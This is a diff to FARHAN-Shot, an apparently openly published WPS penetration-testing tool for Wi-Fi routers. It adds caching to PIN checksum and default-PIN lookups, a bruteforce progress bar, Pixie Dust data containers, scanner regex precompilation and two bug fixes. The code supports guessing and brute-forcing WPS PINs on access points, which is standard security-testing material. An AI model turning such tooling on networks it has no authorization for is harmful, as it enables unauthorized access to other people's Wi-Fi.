@@ -1,5 +1,14 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
+"""
+FARHAN-Shot v2.2.0 — Advanced WPS Penetration Testing Framework
+Author  : Gtajisan (FARHAN-MUH-TASIM)
+GitHub  : https://github.com/Gtajisan/FARHAN-Shot
+Based on: OneShot 0.0.2 (c) 2017 rofl0r
+License : MIT
+
+For authorized security testing only.
+"""
 import sys
 if hasattr(sys.stdout, 'reconfigure'):
     sys.stdout.reconfigure(encoding='utf-8')
@@ -19,16 +28,19 @@ import signal as _signal
 import select as _select
 import json
 from datetime import datetime
+from functools import lru_cache
 import collections
 import statistics
 import csv
 import hashlib
 import base64
 from pathlib import Path
-from typing import Dict, List, Optional, Tuple
+from typing import Dict, List, Optional, Tuple, Set
 import threading
 import queue
 from concurrent.futures import ThreadPoolExecutor, as_completed
+
+__version__ = '2.2.0'
 
 # -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
@@ -768,14 +780,20 @@ class WPSpin:
         }
 
     @staticmethod
-    def checksum(pin):
-        """Standard WPS 8-digit PIN checksum (last digit)."""
+    @lru_cache(maxsize=16384)
+    def checksum(pin: int) -> int:
+        """Standard WPS 8-digit PIN checksum (last digit).
+
+        Result is cached via lru_cache — repeated calls with the same
+        7-digit value (common during bruteforce) are O(1) lookups.
+        """
         accum = 0
-        while pin:
-            accum += (3 * (pin % 10))
-            pin = int(pin / 10)
-            accum += (pin % 10)
-            pin = int(pin / 10)
+        p = pin
+        while p:
+            accum += 3 * (p % 10)
+            p //= 10
+            accum += p % 10
+            p //= 10
         return (10 - accum % 10) % 10
 
     def generate(self, algo, mac):
@@ -877,21 +895,34 @@ class WPSpin:
         res = self.getSuggestedList(mac)
         return res[0] if res else None
 
-    def append_from_pin_csv(self, pin_file_path, mac):
-        """Load static PINs from pins.csv for the given MAC prefix."""
-        try:
-            mac_clean = mac.replace(':', '').upper()
-            with open(pin_file_path, newline='', encoding='utf-8', errors='replace') as csvfile:
-                reader = csv.reader(csvfile)
-                for row in reader:
-                    if len(row) >= 2:
-                        prefix_clean = row[1].replace(':', '').upper()
-                        if mac_clean.startswith(prefix_clean):
-                            self.algos['pinGeneric']['static'].append(row[0])
-        except FileNotFoundError:
-            pass
-        except Exception:
-            pass
+    # Class-level CSV cache: {file_path: [(pin, prefix_no_colons), ...]}
+    # Shared across all WPSpin instances; populated on first load per file path.
+    _csv_cache: Dict[str, List[tuple]] = {}
+
+    def append_from_pin_csv(self, pin_file_path: str, mac: str) -> None:
+        """Load static PINs from pins.csv for the given MAC prefix.
+
+        The file is read and parsed only once per unique path; subsequent calls
+        use an in-memory cache, eliminating repeated disk I/O.
+        """
+        if pin_file_path not in WPSpin._csv_cache:
+            rows: List[tuple] = []
+            try:
+                with open(pin_file_path, newline='', encoding='utf-8',
+                          errors='replace') as csvfile:
+                    for row in csv.reader(csvfile):
+                        if len(row) >= 2:
+                            rows.append((row[0], row[1].replace(':', '').upper()))
+            except FileNotFoundError:
+                pass
+            except Exception:
+                pass
+            WPSpin._csv_cache[pin_file_path] = rows
+
+        mac_clean = mac.replace(':', '').upper()
+        for pin_val, prefix_clean in WPSpin._csv_cache[pin_file_path]:
+            if mac_clean.startswith(prefix_clean):
+                self.algos['pinGeneric']['static'].append(pin_val)
 
     def _suggest(self, mac):
         """Get suggested algorithm IDs for a given MAC address."""
@@ -1223,13 +1254,21 @@ class WPSpin:
                 '94832C', 'E4956E', 'A8B4AE',
             ),
         }
-        res = []
-        for algo_id, masks in algorithms.items():
-            if mac.startswith(masks):
-                res.append(algo_id)
+        # Build OUI->algo reverse lookup map on first call only (lazy init).
+        # Subsequent calls are O(1) dict lookup instead of O(#algos * #OUIs_per_algo).
+        # With ~40 algos × ~15 OUIs avg = ~600 comparisons per query → now 1 dict lookup.
+        if not hasattr(self, '_oui_algo_map'):
+            self._oui_algo_map: Dict[str, List[str]] = {}
+            for _aid, _masks in algorithms.items():
+                for _oui in _masks:
+                    self._oui_algo_map.setdefault(_oui.upper(), []).append(_aid)
+
+        oui6 = mac[:6]
+        res: List[str] = list(self._oui_algo_map.get(oui6, []))
+
         if self.algos['pinGeneric']['static']:
             res.append('pinGeneric')
-        # Fallback for unknown/unrecognized OUIs
+        # Fallback for unknown / unrecognised OUIs
         if not res:
             res = ['pin24', 'pin28', 'pin32']
         return res
@@ -1652,6 +1691,11 @@ def get_hex(line):
 
 # -- Pixie Dust data container ---------------------------------------------------
 class PixiewpsData:
+    """Container for WPS crypto material extracted from a Pixie Dust exchange."""
+
+    __slots__ = ('pke', 'pkr', 'e_hash1', 'e_hash2', 'authkey',
+                 'e_nonce', 'r_nonce', 'e_s1', 'e_s2')
+
     def __init__(self):
         self.pke      = ''
         self.pkr      = ''
@@ -1709,6 +1753,11 @@ class PixiewpsData:
 
 # -- Connection status tracker ---------------------------------------------------
 class ConnectionStatus:
+    """Tracks the WPS exchange state as lines are consumed from wpa_supplicant."""
+
+    __slots__ = ('status', 'last_m_message', 'bssid', 'essid',
+                 'wpa_psk', 'wps_locked', 'lock_wait')
+
     def __init__(self):
         self.status         = ''
         self.last_m_message = 0
@@ -1718,7 +1767,7 @@ class ConnectionStatus:
         self.wps_locked     = False
         self.lock_wait      = 0
 
-    def isFirstHalfValid(self):
+    def isFirstHalfValid(self) -> bool:
         return self.last_m_message > 5
 
     def clear(self):
@@ -1729,6 +1778,11 @@ class ConnectionStatus:
 
 # -- Bruteforce progress tracker -------------------------------------------------
 class BruteforceStatus:
+    """Tracks bruteforce progress and renders a live-updating progress bar."""
+
+    __slots__ = ('start_time', '_start_ts', 'mask', 'last_attempt_time',
+                 'attempts_times', 'counter', 'counter_total', 'statistics_period')
+
     def __init__(self):
         self.start_time        = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
         self._start_ts         = time.time()
@@ -1739,38 +1793,48 @@ class BruteforceStatus:
         self.counter_total     = 0
         self.statistics_period = 5
 
-    def display_status(self):
+    def display_status(self) -> None:
+        """Render progress bar using \\r overwrite so output stays on one line."""
         if not self.attempts_times:
             return
-        avg = statistics.mean(self.attempts_times)
+        # Filter out zero-duration entries to avoid misleading averages
+        valid_times = [t for t in self.attempts_times if t > 0]
+        avg     = statistics.mean(valid_times) if valid_times else 0.0
         elapsed = time.time() - self._start_ts
         elapsed_str = time.strftime('%H:%M:%S', time.gmtime(int(elapsed)))
         try:
             if len(self.mask) == 4:
                 tried = int(self.mask)
+            elif len(self.mask) >= 7:
+                tried = int(self.mask[:4]) * 1000 + int(self.mask[4:7])
             else:
-                tried = int(self.mask[:4]) * 1000 + int(self.mask[4:])
+                tried = 0
         except ValueError:
             tried = 0
         total     = 11000
-        pct       = tried / total * 100
+        pct       = tried / total * 100 if total else 0
         remaining = max(total - tried, 0)
         eta_str   = (time.strftime('%H:%M:%S', time.gmtime(int(remaining * avg)))
                      if avg > 0 and remaining > 0 else '--:--:--')
-        bar_len   = 20
-        filled    = int(bar_len * tried / total)
-        bar       = '#' * filled + '.' * (bar_len - filled)
-        print(f'{info} [{bar}] {pct:.1f}% | #{self.counter_total} | PIN {self.mask} | '
-              f'elapsed {elapsed_str} | ETA {eta_str} | {avg:.1f}s/pin')
+        bar_len  = 20
+        filled   = int(bar_len * pct / 100)
+        bar      = '#' * filled + '.' * (bar_len - filled)
+        rate_str = f'{1/avg:.2f}/s' if avg > 0 else '?/s'
+        # \r keeps the line in-place; flush forces immediate display
+        sys.stdout.write(
+            f'\r{info} [{bar}] {pct:5.1f}% | #{self.counter_total:>5} | '
+            f'PIN {self.mask:<8} | {elapsed_str} elapsed | ETA {eta_str} | {rate_str}   '
+        )
+        sys.stdout.flush()
 
-    def registerAttempt(self, mask):
+    def registerAttempt(self, mask: str) -> None:
         self.mask = mask
         self.counter += 1
         self.counter_total += 1
         current_time = time.time()
         self.attempts_times.append(current_time - self.last_attempt_time)
         self.last_attempt_time = current_time
-        if self.counter == self.statistics_period:
+        if self.counter >= self.statistics_period:
             self.counter = 0
             self.display_status()
 
@@ -2696,7 +2760,36 @@ class Companion:
 
 # -- Wi-Fi scanner ----------------------------------------------------------------
 class WiFiScanner:
-    def __init__(self, interface, vuln_list=None, channel_filter=None):
+    """Scan for WPS-enabled access points using iw and present an interactive table."""
+
+    # Pre-compile all iw-output parsing regexes at class level so they are
+    # compiled exactly once regardless of how many scan calls are made.
+    _MATCHERS: Optional[Dict] = None
+
+    @classmethod
+    def _get_matchers(cls):
+        if cls._MATCHERS is None:
+            cls._MATCHERS = {
+                re.compile(r'BSS (\S+)( )?\(on \w+\)'):               'network',
+                re.compile(r'SSID: (.*)'):                              'essid',
+                re.compile(r'signal: ([+-]?([0-9]*[.])?[0-9]+) dBm'):  'level',
+                re.compile(r'(capability): (.+)'):                      'security',
+                re.compile(r'(RSN):\t [*] Version: (\d+)'):            'security',
+                re.compile(r'(WPA):\t [*] Version: (\d+)'):            'security',
+                re.compile(r'WPS:\t [*] Version: (([0-9]*[.])?[0-9]+)'): 'wps',
+                re.compile(r' [*] AP setup locked: (0x[0-9]+)'):       'wps_locked',
+                re.compile(r' [*] Model: (.*)'):                        'model',
+                re.compile(r' [*] Model Number: (.*)'):                 'model_number',
+                re.compile(r' [*] Device name: (.*)'):                  'device_name',
+                re.compile(r' [*] Manufacturer: (.*)'):                 'manufacturer',
+                re.compile(r' [*] Serial Number: (.*)'):                'serial',
+                re.compile(r'freq: (\d+)'):                             'freq',
+                re.compile(r' [*] Version2: (\S+)'):                   'wps2',
+                re.compile(r'.*Authentication suites: (.*)'):           'wpa3',
+            }
+        return cls._MATCHERS
+
+    def __init__(self, interface: str, vuln_list=None, channel_filter=None):
         self.interface      = interface
         self.vuln_list      = vuln_list
         self.channel_filter = channel_filter  # int or None
@@ -2850,24 +2943,27 @@ class WiFiScanner:
         lines    = proc.stdout.splitlines()
         networks = []
 
-        matchers = {
-            re.compile(r'BSS (\S+)( )?\(on \w+\)'):              handle_network,
-            re.compile(r'SSID: (.*)'):                             handle_essid,
-            re.compile(r'signal: ([+-]?([0-9]*[.])?[0-9]+) dBm'): handle_level,
-            re.compile(r'(capability): (.+)'):                     handle_securityType,
-            re.compile(r'(RSN):\t [*] Version: (\d+)'):           handle_securityType,
-            re.compile(r'(WPA):\t [*] Version: (\d+)'):           handle_securityType,
-            re.compile(r'WPS:\t [*] Version: (([0-9]*[.])?[0-9]+)'): handle_wps,
-            re.compile(r' [*] AP setup locked: (0x[0-9]+)'):      handle_wpsLocked,
-            re.compile(r' [*] Model: (.*)'):                       handle_model,
-            re.compile(r' [*] Model Number: (.*)'):                handle_modelNumber,
-            re.compile(r' [*] Device name: (.*)'):                 handle_deviceName,
-            re.compile(r' [*] Manufacturer: (.*)'):                handle_manufacturer,
-            re.compile(r' [*] Serial Number: (.*)'):               handle_serial,
-            re.compile(r'freq: (\d+)'):                            handle_freq,
-            re.compile(r' [*] Version2: (\S+)'):                   handle_wpsv2,
-            re.compile(r'.*Authentication suites: (.*)'):          handle_wpa3,
+        # Map pre-compiled class-level patterns to local handler functions.
+        # Regexes are compiled once per process lifetime via _get_matchers().
+        _label_to_handler = {
+            'network':      handle_network,
+            'essid':        handle_essid,
+            'level':        handle_level,
+            'security':     handle_securityType,
+            'wps':          handle_wps,
+            'wps_locked':   handle_wpsLocked,
+            'model':        handle_model,
+            'model_number': handle_modelNumber,
+            'device_name':  handle_deviceName,
+            'manufacturer': handle_manufacturer,
+            'serial':       handle_serial,
+            'freq':         handle_freq,
+            'wps2':         handle_wpsv2,
+            'wpa3':         handle_wpa3,
         }
+        matchers = {re_obj: _label_to_handler[lbl]
+                    for re_obj, lbl in self._get_matchers().items()
+                    if lbl in _label_to_handler}
 
         for line in lines:
             if line.startswith('command failed:'):
@@ -3471,7 +3567,7 @@ class WeakAlgorithmDetector:
             'pinAVMFritz', 'pinZyxel',
         }
         algo_names = [p['name'] for p in suggested]
-        algo_ids   = [p.get('algo_id', '') for p in suggested]
+        algo_ids   = [p.get('id', '') for p in suggested]  # BUG FIX: key is 'id' not 'algo_id'
         detected_weak   = [a for a in algo_ids if a in weak_algos]
         detected_strong = [a for a in algo_ids if a in strong_algos]
         print(f'{info} Algorithm analysis for {bssid}:')
@@ -3772,7 +3868,7 @@ def die(msg):
 
 def usage():
     return """
-FARHAN-Shot v2.1.0 -- Advanced WPS Penetration Testing Tool
+FARHAN-Shot v2.2.0 -- Advanced WPS Penetration Testing Tool
 Based on OneShot 0.0.2 (c) 2017 rofl0r | Enhanced by Gtajisan
 
 %(prog)s <arguments>
@@ -3849,10 +3945,13 @@ if __name__ == '__main__':
     import argparse
 
     parser = argparse.ArgumentParser(
-        description='FARHAN-Shot v2.1.0 -- Advanced WPS Pen-Testing Tool',
+        description=f'FARHAN-Shot v{__version__} -- Advanced WPS Pen-Testing Tool',
         epilog='Example: %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K',
         formatter_class=argparse.RawTextHelpFormatter
     )
+
+    parser.add_argument('--version', action='version',
+                        version=f'FARHAN-Shot v{__version__}')
 
     # Interface
     parser.add_argument('-i', '--interface', type=str,
@@ -4115,7 +4214,7 @@ if __name__ == '__main__':
                         if getattr(args, 'pin_algo', None) and not _forced_pin:
                             try:
                                 _gen    = WPSpin()
-                                _mac    = WPSpin.Mac(args.bssid)
+                                _mac    = NetworkAddress(args.bssid)  # BUG FIX: WPSpin has no .Mac attribute
                                 _method = getattr(_gen, args.pin_algo, None)
                                 if _method:
                                     _raw = _method(_mac)
